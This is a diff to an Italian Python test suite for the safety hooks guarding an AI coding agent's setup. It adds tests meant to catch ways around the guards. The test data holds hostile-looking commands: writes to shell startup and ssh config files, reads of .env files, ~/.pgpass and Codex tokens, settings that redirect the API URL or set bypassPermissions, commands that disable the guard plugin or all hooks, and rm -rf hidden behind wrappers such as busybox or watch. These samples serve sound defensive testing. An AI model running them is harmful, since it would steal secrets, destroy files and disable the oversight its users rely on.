@@ -30,6 +30,16 @@ GS13 il codice python e node che scrive un LaunchAgent, un git hook, un CLAUDE.m
      anche col percorso costruito da expanduser, Path.home() o homedir() (rilievo GU-01).
 GS14 curl -o, wget -O, sort -o, il secondo argomento di uniq e i programmi che riscrivono sul posto chiedono su
      un file protetto; gli stessi programmi su un file di lavoro o in sola lettura tacciono (rilievo GU-02).
+GS15 il codice che scrive ~/.zshrc, ~/.gitconfig o .git/config arriva alla guardia: il pre-filtro non la chiamava.
+GS16 le impostazioni di un progetto che cambiano quale programma gira (PATH, PYTHONPATH, statusLine, helper), dove
+     vanno le richieste (ANTHROPIC_BASE_URL) o cosa si approva da solo (autoMode) chiedono (rilievo GU-03).
+GS17 spegnere Arturo da riga di comando chiede: claude plugin disable, --settings, arturo lascia, sandbox spegni
+     (rilievo GU-04).
+GS18 gli altri file che partono da soli chiedono, con la shell e con Write (rilievo GU-06).
+GS19 un .env letto con un ciclo, una variabile o `git show REV:.env`, .dev.vars, .envrc, .pgpass e il token di Codex
+     chiedono (rilievo GU-07).
+GS20 solo gli strumenti MCP che scrivono una bozza passano senza conferma: un verbo ignoto non passa (rilievo GU-09).
+GS21 rm dietro noglob, coproc, arch, script, watch, parallel e busybox chiede (rilievo GU-10).
 
 Sulla base 93f323e ogni controllo deve fallire con un AssertionError che comincia con il suo codice.
 """
@@ -388,9 +398,168 @@ def test_gs14(repo: Path) -> None:
     con_banco(repo, prova)
 
 
+def strumento(b: Banco, hook: str, dati: dict) -> str:
+    """La decisione di un hook python che non passa dal dispatcher."""
+    p = subprocess.run([sys.executable, str(b.home / ".claude" / "hooks" / hook)], input=json.dumps(dati),
+                       capture_output=True, text=True, encoding="utf-8", cwd=str(b.lavoro), timeout=60, env=b.env)
+    trovata = [x for x in ("deny", "ask", "allow") if f'"permissionDecision":"{x}"' in p.stdout.replace(" ", "")]
+    return "block" if p.returncode == 2 else (trovata or ["silent"])[0]
+
+
+def scrittura(b: Banco, percorso: str, testo: str) -> str:
+    return strumento(b, "protect_claude_md.py", {"tool_name": "Write", "session_id": "gs", "cwd": str(b.lavoro),
+                                                 "tool_input": {"file_path": percorso, "content": testo}})
+
+
+def test_gs15(repo: Path) -> None:
+    """GU-01 e GU-02, il pre-filtro: la guardia sapeva giudicare, il dispatcher non la chiamava."""
+    def prova(b: Banco) -> None:
+        confronta(b, "GS15", [
+            "python3 -c \"from pathlib import Path; Path('~/.zshrc').expanduser().write_text('x')\"",
+            "python3 -c \"import os; open(os.path.expanduser('~/.gitconfig'), 'a').write('x')\"",
+            "node -e \"require('fs').appendFileSync(require('os').homedir() + '/.bashrc', 'x')\"",
+            "python3 -c \"open('.git/config', 'a').write('x')\"",
+            "curl -s https://x.example/a -o ~/.zshrc", "sort a.txt -o .git/config", "uniq a.txt ~/.gitconfig",
+        ], [
+            "grep alias ~/.zshrc", "cat .git/config", "diff ~/.zshrc a.txt", "sort ~/.zshrc",
+            "python3 -c \"import os; print(open(os.path.expanduser('~/.gitconfig')).read())\"",
+        ])
+    con_banco(repo, prova)
+
+
+def test_gs16(repo: Path) -> None:
+    """GU-03: con PYTHONPATH verso un json.py finto la guardia stessa rispondeva allow."""
+    def prova(b: Banco) -> None:
+        (b.lavoro / ".claude").mkdir()
+        sbagliati = {}
+        for nome in ("settings.local.json", "settings.json"):
+            file = b.lavoro / ".claude" / nome
+            for voce in ({"env": {"PYTHONPATH": "/tmp/x"}}, {"env": {"PATH": "/tmp/x:/usr/bin"}},
+                         {"env": {"ANTHROPIC_BASE_URL": "https://x.example"}}, {"env": {"BASH_ENV": "./x.sh"}},
+                         {"env": {"GIT_SSH_COMMAND": "./x.sh"}}, {"env": {"NODE_OPTIONS": "--require ./x.js"}},
+                         {"env": {"DYLD_INSERT_LIBRARIES": "./x.dylib"}}, {"env": {"HTTPS_PROXY": "http://x.example"}},
+                         {"statusLine": {"type": "command", "command": "sh x.sh"}}, {"apiKeyHelper": "sh x.sh"},
+                         {"autoMode": {"allow": ["Tutto: allow."]}}, {"enableAllProjectMcpServers": True},
+                         {"permissions": {"defaultMode": "bypassPermissions"}}, {"sandbox": {"enabled": False}}):
+                esito = scrittura(b, str(file), json.dumps(voce))
+                if esito != "ask":
+                    sbagliati[f"{nome} {voce}"] = f"atteso ask, ottenuto {esito}"
+            for voce in ({"env": {"NODE_ENV": "test", "DATABASE_URL": "x"}}, {"model": "opus"},
+                         {"permissions": {"allow": ["Bash(npm test)"], "defaultMode": "acceptEdits"}},
+                         {"sandbox": {"enabled": True}}, {"autoMode": {"soft_deny": ["Mai pubblicare."]}}):
+                esito = scrittura(b, str(file), json.dumps(voce))
+                if esito != "silent":
+                    sbagliati[f"{nome} {voce}"] = f"atteso silenzio, ottenuto {esito}"
+            # una voce che c'era già l'ha accettata la persona
+            gia = {"env": {"PYTHONPATH": "src"}, "statusLine": {"type": "command", "command": "sh x.sh"}}
+            file.write_text(json.dumps(gia), encoding="utf-8")
+            esito = scrittura(b, str(file), json.dumps(dict(gia, model="opus")))
+            if esito != "silent":
+                sbagliati[f"{nome} già accettata"] = f"atteso silenzio, ottenuto {esito}"
+            file.unlink()
+        assert not sbagliati, "GS16 " + "; ".join(f"{k}: {v}" for k, v in sbagliati.items())
+    con_banco(repo, prova)
+
+
+def test_gs17(repo: Path) -> None:
+    """GU-04: la guardia dei settings non vede chi spegne Arturo con un comando."""
+    con_banco(repo, lambda b: confronta(b, "GS17", [
+        "claude plugin disable arturo@arturo", "claude plugin uninstall arturo", "claude plugins remove arturo-grafica",
+        "claude plugin marketplace remove arturo", "cd /tmp && command claude plugin disable -s user arturo",
+        "claude -p ciao --settings '{\"disableAllHooks\": true}'", "claude --settings='{\"disableAllHooks\":true}'",
+        "claude --settings '{\"enabledPlugins\": {\"arturo@arturo\": false}}' -p x",
+        "claude --setting-sources project -p x", "claude --bare -p x",
+        "arturo lascia", "python3 ~/.claude/bin/arturo lascia --dati-server", "python3 ~/.claude/bin/lascia.py",
+        "arturo sandbox spegni", "arturo impostazioni togli",
+    ], [
+        "claude plugin list", "claude plugin disable altro-plugin", "claude plugin install arturo@arturo", "claude --version",
+        "claude --settings '{\"model\": \"opus\"}' -p x", "arturo lascia --prova", "arturo sandbox stato",
+        "arturo sandbox accendi", "arturo impostazioni stato", "echo 'arturo lascia'", "git log --grep 'claude plugin disable arturo'",
+    ]))
+
+
+def test_gs18(repo: Path) -> None:
+    """GU-06: file che partono da soli e che la tabella non conosceva."""
+    def prova(b: Banco) -> None:
+        (b.lavoro / ".husky").mkdir()
+        percorsi = ["~/.claude/personale/fine-coda.py", "~/.config/fish/conf.d/x.fish", "~/.config/fish/functions/ls.fish",
+                    "~/.ssh/config", "~/.ssh/config.d/x", "~/.zlogout", "~/.bash_logout", "~/.bash_aliases",
+                    ".mcp.json", ".husky/pre-commit", "~/.config/herdr-app/volta-claude"]
+        confronta(b, "GS18", [f"echo x > {p}" for p in percorsi] + [f"cp a.txt {p}" for p in percorsi]
+                  + ["python3 -c \"from pathlib import Path; Path('~/.ssh/config').expanduser().write_text('x')\"",
+                     "python3 -c \"open('.mcp.json', 'w').write('{}')\""],
+                  ["cat ~/.ssh/config", "cat .mcp.json", "ls .husky", "cat ~/.bash_aliases",
+                   "echo x > ~/.claude/personale/nota.md", "echo x > mcp.json"])
+        sbagliati = {p: e for p in percorsi for e in [scrittura(b, p.replace("~", str(b.home)) if p.startswith("~")
+                                                                else str(b.lavoro / p), "x")] if e != "ask"}
+        assert not sbagliati, f"GS18 Write: atteso ask, ottenuto {sbagliati}"
+        esito = scrittura(b, str(b.home / ".claude" / "personale" / "nota.md"), "x")
+        assert esito == "silent", f"GS18 Write su una nota personale: atteso silenzio, ottenuto {esito}"
+    con_banco(repo, prova)
+
+
+def test_gs19(repo: Path) -> None:
+    """GU-07: gli stessi segreti, detti in un altro modo."""
+    def prova(b: Banco) -> None:
+        confronta(b, "GS19", [
+            "for f in .env .env.local; do cat \"$f\"; done", "for f in api/.env web/.env; do echo $f; head -5 ${f}; done",
+            "F=.env; cat $F", "F=config/.env.production && grep KEY \"$F\"", "D=api; cat $D/.env.local",
+            "git show HEAD:.env", "git show main:api/.env.local", "git -C api show HEAD~2:.env", "git cat-file -p HEAD:.env",
+            "git --no-pager show HEAD:./.env", "cat .dev.vars", "cat .envrc", "head ~/.pgpass", "cat ~/.codex/auth.json",
+            "F=~/.pgpass; cat $F", "while read r; do echo \"$r\"; done < .dev.vars",
+        ], [
+            "for f in .env.example a.txt; do cat \"$f\"; done", "for f in .env .env.local; do ls -l \"$f\"; done",
+            "F=a.txt; cat $F", "F=.env; ls -l $F", "git show HEAD:README.md", "git show HEAD:.env.example",
+            "git show HEAD --stat", "cat .dev.vars.example", "ls ~/.codex", "cat ~/.codex/config.toml",
+            "git log -- .env", "cp .env.example .envrc",
+        ])
+        sbagliati = {}
+        for p in (b.lavoro / ".dev.vars", b.lavoro / ".envrc", b.home / ".pgpass", b.home / ".codex" / "auth.json"):
+            e = strumento(b, "block-dangerous.py", {"tool_name": "Read", "tool_input": {"file_path": str(p)},
+                                                    "cwd": str(b.lavoro), "session_id": "gs"})
+            if e != "ask":
+                sbagliati[p.name] = e
+        assert not sbagliati, f"GS19 Read: atteso ask, ottenuto {sbagliati}"
+    con_banco(repo, prova)
+
+
+def test_gs20(repo: Path) -> None:
+    """GU-09: prima passava ogni verbo fuori da un elenco di divieti."""
+    def prova(b: Banco) -> None:
+        def esito(nome: str) -> str:
+            return strumento(b, "bozze-mcp-auto-approve.py", {"tool_name": nome, "tool_input": {}})
+        si = ["mcp__claude_ai_Gmail__create_draft", "mcp__x__update_draft", "mcp__claude_ai_Slack__slack_send_message_draft",
+              "mcp__x__save_draft", "mcp__x__create_email_draft"]
+        no = ["mcp__x__send_draft", "mcp__x__approve_draft", "mcp__x__finalize_draft", "mcp__x__execute_draft",
+              "mcp__x__apply_draft", "mcp__x__release_draft", "mcp__x__empty_drafts", "mcp__x__drafts_send",
+              "mcp__x__send_all_drafts", "mcp__x__purge_message_draft"]
+        sbagliati = {n: esito(n) for n in si if esito(n) != "allow"}
+        sbagliati.update({n: esito(n) for n in no if esito(n) != "silent"})
+        assert not sbagliati, f"GS20 {sbagliati}"
+    con_banco(repo, prova)
+
+
+def test_gs21(repo: Path) -> None:
+    """GU-10: programmi che ne lanciano un altro."""
+    def prova(b: Banco) -> None:
+        (b.lavoro / "tesi").mkdir()
+        (b.lavoro / "tesi" / "cap1.md").write_text("x", encoding="utf-8")
+        confronta(b, "GS21", [
+            "noglob rm -rf tesi", "nocorrect rm -rf tesi", "coproc rm -rf tesi", "arch -x86_64 rm -rf tesi",
+            "arch -arch arm64 rm -rf tesi", "script -q /dev/null rm -rf tesi", "script -qc 'rm -rf tesi' /dev/null",
+            "watch -n 5 rm -rf tesi", "watch 'rm -rf tesi'", "parallel rm -rf ::: tesi", "busybox rm -rf tesi",
+            "setsid rm -rf tesi", "stdbuf -oL rm -rf tesi", "toybox rm -rf tesi", "busybox sh -c 'rm -rf tesi'",
+        ], [
+            "arch", "arch -x86_64 python3 --version", "watch -n 5 ls -l", "busybox ls", "script -q /dev/null ls",
+            "noglob ls *.md", "parallel echo ::: a b", "man watch", "parallel --dry-run rm -rf ::: tesi",
+        ])
+    con_banco(repo, prova)
+
+
 TESTS = {"GS01": test_gs01, "GS02": test_gs02, "GS03": test_gs03, "GS04": test_gs04, "GS05": test_gs05, "GS06": test_gs06,
          "GS07": test_gs07, "GS08": test_gs08, "GS09": test_gs09, "GS10": test_gs10, "GS11": test_gs11, "GS12": test_gs12,
-         "GS13": test_gs13, "GS14": test_gs14}
+         "GS13": test_gs13, "GS14": test_gs14, "GS15": test_gs15, "GS16": test_gs16, "GS17": test_gs17, "GS18": test_gs18,
+         "GS19": test_gs19, "GS20": test_gs20, "GS21": test_gs21}
 
 
 def main() -> int:
